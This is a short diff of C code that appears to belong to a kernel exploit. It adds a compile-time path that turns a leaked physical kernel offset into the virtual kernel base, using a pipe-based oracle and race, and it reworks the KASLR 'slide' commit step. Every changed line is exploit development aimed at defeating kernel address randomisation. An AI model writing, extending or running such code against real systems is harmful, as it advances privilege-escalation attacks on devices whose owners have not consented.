@@ -2396,6 +2396,10 @@ int app_trigger_fops_slide_route(void) {
 }
 #endif
 
+#if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
+static int slide_leak_virtual_base(uintptr_t physical_offset);
+#endif
+
 static int slide_leak_physical_base(void) {
   size_t started = gettime_ns();
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
@@ -2582,8 +2586,15 @@ static int slide_leak_physical_base(void) {
     return 0;
   }
   size_t elapsed_ms = (size_t)((gettime_ns() - started) / 1000000ULL);
+#if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
+  pr_success("p0 physical elapsed_ms=%zu; resolving virtual kernel base\n",
+             elapsed_ms);
+  reset_pipe_attempt();
+  return slide_leak_virtual_base(offset);
+#else
   pr_success("p0 physical elapsed_ms=%zu\n", elapsed_ms);
   return slide_commit_stext(KIMAGE_TEXT_BASE + offset, "physical");
+#endif
 #endif
 }
 
@@ -2803,7 +2814,7 @@ int run_p0_pipe_oracle_diagnostic(int fd) {
 }
 #endif
 
-static int slide_commit_stext(uint64_t stext, const char *source) {
+static int __attribute__((unused)) slide_commit_stext(uint64_t stext, const char *source) {
   if (stext < KIMAGE_TEXT_BASE) {
     return 0;
   }
